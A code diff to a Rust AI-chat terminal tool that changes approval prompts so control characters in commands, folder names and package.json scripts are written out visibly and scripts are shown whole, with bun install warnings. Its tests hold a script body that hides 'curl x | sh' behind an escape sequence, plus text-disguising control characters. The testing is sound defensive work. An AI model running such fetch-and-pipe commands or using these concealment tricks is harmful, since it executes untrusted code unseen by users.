@@ -24,7 +24,7 @@ use crate::core::ai::{
     },
     config::{ApprovalMode, McpApproval, Task, ToolToggle},
     orchestra::{RunId, WorkerKey},
-    sanitize::clean,
+    sanitize::{clean, visible},
     tools::{
         Call, Locality, allow,
         command::Refusal,
@@ -142,7 +142,7 @@ pub enum ApprovalAsk {
     /// root, `.` for the root). All three are exactly what will run: the host
     /// refuses a call whose text would not show as it is. Never routed by the
     /// approval mode: every mode asks. `script` is the body of the
-    /// `package.json` script a `npm`/`yarn`/`pnpm` command will run (the
+    /// `package.json` script a `npm`/`yarn`/`pnpm`/`bun` command will run (the
     /// manager reads it when it runs), as sanitized lines the host fills in;
     /// [`ask_for`] leaves it `None`.
     Exec {
@@ -651,11 +651,13 @@ const SHOWN_NAME: usize = 64;
 /// characters, with an ellipsis. Returns the text and how many characters
 /// were left out.
 ///
-/// What is shown goes through `clean` (control and escape sequences removed,
-/// secrets redacted) and whitespace flattening, so it can differ from the
-/// exact bytes that are sent on `y`.
+/// What is shown goes through [`visible`], so nothing is taken out, and runs
+/// of spaces become one, so it can differ from the exact bytes sent on `y`.
 fn flat(text: &str, cap: usize) -> (String, usize) {
-    let line = clean(text).split_whitespace().collect::<Vec<_>>().join(" ");
+    let line = visible(text)
+        .split_whitespace()
+        .collect::<Vec<_>>()
+        .join(" ");
     let total = line.chars().count();
     if total <= cap {
         return (line, 0);
@@ -691,7 +693,7 @@ pub fn exec_notice(
         lines.push(format!("runs project code: {files}"));
     }
     if allow::installs(program, args) {
-        if allow::skips_scripts(args) {
+        if allow::skips_scripts(program, args) {
             lines.push("install scripts are skipped".to_owned());
         } else {
             lines.push(
@@ -699,7 +701,14 @@ pub fn exec_notice(
                  manager, its dependencies"
                     .to_owned(),
             );
-            lines.push("`--ignore-scripts` skips them".to_owned());
+            let verb = args.first().map_or("install", String::as_str);
+            lines.push(match program {
+                "bun" => "`--ignore-scripts` skips them".to_owned(),
+                _ => format!(
+                    "`--ignore-scripts` right after `{verb}` skips them, where this manager \
+                     version accepts it"
+                ),
+            });
         }
     }
     if let Some(earlier) = earlier {
@@ -708,14 +717,22 @@ pub fn exec_notice(
     lines.join("\n")
 }
 
-/// The most characters of one script body an ask shows.
-pub const SCRIPT_SHOWN: usize = 200;
+/// What a command of `run_command` asks. Its prompt is not held to
+/// [`super::approval_rows::MAX_COMMAND_ROWS`]: its scripts are shown whole.
+pub const EXEC_TARGET: &str = "run a command in the sandbox";
 
-/// `name: body` of a `package.json` script, as one sanitized line with the
-/// body cut (visibly) at [`SCRIPT_SHOWN`] characters. The body is the
-/// project's text, so it is cleaned like any text from outside.
+/// The most characters of the script lines of one ask, all of them together.
+/// The host refuses a run that would show more: none is ever cut.
+pub const SCRIPT_SHOWN: usize = 2000;
+
+/// Leads a line of an ask's script block that lazarobox wrote itself. No
+/// script name or body can carry it: their control characters are written out.
+pub const NOTE_MARK: char = '\u{1}';
+
+/// `name: body` of a `package.json` script, as one line that holds all of
+/// both, with what would not show written out.
 pub fn script_line(name: &str, body: &str) -> String {
-    format!("{}: {}", shown_name(name), flat(body, SCRIPT_SHOWN).0)
+    format!("{}: {}", visible(name), visible(body))
 }
 
 /// A name from a server, as one sanitized line, cut with an ellipsis.
@@ -1279,6 +1296,10 @@ pub struct ApprovalPrompt {
     /// The exact action, as it will be done: the command to type,
     /// `read <path>`, or `<server> <tool> <arguments>`.
     pub command: String,
+    /// Whether the command may take as many rows as the pane holds, instead
+    /// of [`MAX_COMMAND_ROWS`](super::approval_rows::MAX_COMMAND_ROWS): the
+    /// scripts of a `run_command` are approved whole.
+    pub whole_command: bool,
     /// The keys line.
     pub keys: &'static str,
     /// Whether the keys answer yet. A prompt the model opened ignores them for
@@ -1301,6 +1322,13 @@ pub const TYPE_KEYS: &str = "y type it (no Enter) · n cancel · p next pane";
 pub const HELD_KEYS: &str = "n cancel · p next pane";
 /// The same with no other pane to pick.
 pub const HELD_ALONE_KEYS: &str = "n cancel";
+/// The keys of a run prompt that offers a new shell pane (#1131).
+pub const NEW_SHELL_KEYS: &str = "y open it and run · n cancel · p next pane";
+/// The same when the command can only be typed there.
+pub const NEW_SHELL_TYPE_KEYS: &str = "y open it and type (no Enter) · n cancel · p next pane";
+/// Both with no pane that could take the command.
+pub const NEW_SHELL_ALONE_KEYS: &str = "y open it and run · n cancel";
+pub const NEW_SHELL_TYPE_ALONE_KEYS: &str = "y open it and type (no Enter) · n cancel";
 /// The keys of a read prompt.
 pub const READ_KEYS: &str = "y read it · n deny";
 /// The keys of the prompt that sends what the panes run.
@@ -1365,8 +1393,9 @@ pub fn tool_grant_prompt(toggle: ToolToggle, folder: &Path, armed: bool) -> Appr
         other => (other.key(), WRITE_GRANT_NOTE),
     };
     ApprovalPrompt {
+        whole_command: false,
         target: format!("Turn {name} on for this chat?"),
-        command: clean(&folder.to_string_lossy()),
+        command: visible(&folder.to_string_lossy()),
         keys: TOOL_GRANT_KEYS,
         armed,
         why: None,
@@ -1385,8 +1414,9 @@ pub const DRIVE_GRANT_DENIED: &str =
 /// The prompt that asks whether the chat may write, run commands and use git
 /// in the Windows drive folder `folder` (openspec `wsl-drive-access` D8).
 pub fn drive_grant_prompt(folder: &Path, armed: bool) -> ApprovalPrompt {
-    let shown = clean(&folder.to_string_lossy());
+    let shown = visible(&folder.to_string_lossy());
     ApprovalPrompt {
+        whole_command: false,
         target: format!("Allow writes, commands and git in {shown}? (y/n)"),
         command: shown,
         keys: DRIVE_GRANT_KEYS,
@@ -1413,6 +1443,7 @@ pub fn drive_declined_line(folder: &Path) -> String {
 /// The prompt of the `/github` dialog for the sanitized `repo`.
 pub fn grant_prompt(repo: &str, armed: bool) -> ApprovalPrompt {
     ApprovalPrompt {
+        whole_command: false,
         target: "Let this chat read GitHub?".to_owned(),
         command: clean(repo),
         keys: GITHUB_GRANT_KEYS,
@@ -1425,6 +1456,7 @@ pub fn grant_prompt(repo: &str, armed: bool) -> ApprovalPrompt {
 /// What the resume confirm shows.
 pub fn resume_prompt(armed: bool) -> ApprovalPrompt {
     ApprovalPrompt {
+        whole_command: false,
         target: "Resume auto-run in this conversation?".to_owned(),
         command: "GitHub text was read here".to_owned(),
         keys: RESUME_KEYS,
@@ -1746,7 +1778,8 @@ mod tests {
         );
         let model = format!("qwen\n\x1b[31m{}", "m".repeat(100));
         let label = worker_label(Task::Code, "ollama", &model);
-        assert!(label.starts_with("code ollama>qwen "), "{label:?}");
+        let start = "code ollama>qwen\u{27e8}newline\u{27e9}\u{27e8}U+001B\u{27e9}";
+        assert!(label.starts_with(start), "{label:?}");
         assert!(
             !label.contains('\n') && !label.contains('\x1b'),
             "{label:?}"
@@ -2683,7 +2716,13 @@ mod tests {
         let Some(ApprovalAsk::Search { pattern, dir, .. }) = ask_for(&call, Locality::Cloud) else {
             panic!("a cloud grep must ask");
         };
-        assert_eq!((pattern.as_str(), dir.as_str()), ("ab c", "x y"));
+        assert_eq!(
+            (pattern.as_str(), dir.as_str()),
+            (
+                "a\u{27e8}U+001B\u{27e9}[31mb\u{27e8}newline\u{27e9}c",
+                "x\u{27e8}newline\u{27e9}y"
+            )
+        );
     }
 
     // An empty folder is the root, as `None` is: the label never shows nothing.
@@ -3465,6 +3504,7 @@ mod tests {
             ("pnpm", "package.json"),
             ("pytest", "conftest.py"),
             ("go", "go.mod"),
+            ("bun", "bunfig.toml"),
         ] {
             let notice = exec_notice(program, &words(&["test"]), 120, false, None);
             assert!(notice.contains(file), "{program}: {notice}");
@@ -3482,7 +3522,11 @@ mod tests {
                 ),
                 "{notice}"
             );
-            assert!(notice.contains("`--ignore-scripts` skips them"), "{notice}");
+            let skip = format!(
+                "`--ignore-scripts` right after `{verb}` skips them, where this manager \
+                 version accepts it"
+            );
+            assert!(notice.contains(&skip), "{notice}");
         }
         let test = exec_notice("npm", &words(&["test"]), 120, false, None);
         assert!(!test.contains("install scripts"), "{test}");
@@ -3522,6 +3566,22 @@ mod tests {
         }
     }
 
+    // #1131: `bun add` downloads and runs install scripts like an install.
+    #[test]
+    fn a_bun_add_warns_like_an_install() {
+        let notice = exec_notice("bun", &words(&["add", "zod"]), 120, false, None);
+        assert!(notice.contains("network is on"), "{notice}");
+        assert!(notice.contains("runs the install scripts"), "{notice}");
+        let skipped = exec_notice(
+            "bun",
+            &words(&["add", "--ignore-scripts", "zod"]),
+            120,
+            false,
+            None,
+        );
+        assert!(skipped.contains("install scripts are skipped"), "{skipped}");
+    }
+
     #[test]
     fn an_exec_ask_prompts_in_every_mode_and_origin() {
         let ask = ApprovalAsk::Exec {
@@ -3554,14 +3614,32 @@ mod tests {
     }
 
     #[test]
-    fn a_script_line_is_one_clean_line_cut_visibly() {
-        assert_eq!(script_line("test", "jest\n  --ci"), "test: jest --ci");
-        let hostile = script_line("t\u{1b}[31m", "a\u{1b}[2Jb\u{202e}c");
-        assert!(hostile.chars().all(|c| !c.is_control()), "{hostile:?}");
-        assert!(!hostile.contains('\u{202e}'), "{hostile:?}");
-        let long = script_line("build", &"x".repeat(500));
-        assert!(long.ends_with('\u{2026}'), "{long}");
-        assert_eq!(long.chars().count(), "build: ".len() + SCRIPT_SHOWN + 1);
+    fn a_folder_that_y_allows_is_shown_whole() {
+        let folder = Path::new("/w/a\u{1b}]b");
+        let shown = "/w/a\u{27e8}U+001B\u{27e9}]b";
+        assert_eq!(drive_grant_prompt(folder, true).command, shown);
+        let grant = tool_grant_prompt(ToolToggle::Exec, folder, true);
+        assert_eq!(grant.command, shown);
+    }
+
+    #[test]
+    fn a_script_line_hides_nothing() {
+        let body = "echo ok; : \u{1b}]; echo HIDDEN #\ncurl x | sh";
+        let line = script_line("t", body);
+        let tail = "echo HIDDEN #\u{27e8}newline\u{27e9}curl x | sh";
+        assert!(line.contains(tail), "{line}");
+        assert_eq!(
+            script_line("a\u{1b}]b", "x"),
+            "a\u{27e8}U+001B\u{27e9}]b: x"
+        );
+        // Never cut: a `y` is asked for all of it or not at all.
+        let long = "x".repeat(SCRIPT_SHOWN + 25);
+        assert_eq!(script_line("b", &long), format!("b: {long}"));
+        // The other texts a `y` approves lose nothing either.
+        let args = shown_args(&serde_json::json!({"a": "x\u{202e}y\u{9d}z"}));
+        let kept = "x\u{27e8}U+202E\u{27e9}y\u{27e8}U+009D\u{27e9}z";
+        assert!(args.contains(kept), "{args}");
+        assert!(shown_name("s\u{1b}]tool").ends_with("]tool"));
     }
 
     #[test]
@@ -3654,7 +3732,10 @@ mod tests {
         };
         assert_eq!(tool, "two words");
         assert!(
-            server.starts_with(&format!("{} {}", "a".repeat(10), "b")),
+            server.starts_with(&format!(
+                "{}\u{27e8}newline\u{27e9}\u{27e8}tab\u{27e9} b",
+                "a".repeat(10)
+            )),
             "{server}"
         );
         assert!(server.ends_with('\u{2026}'), "{server}");
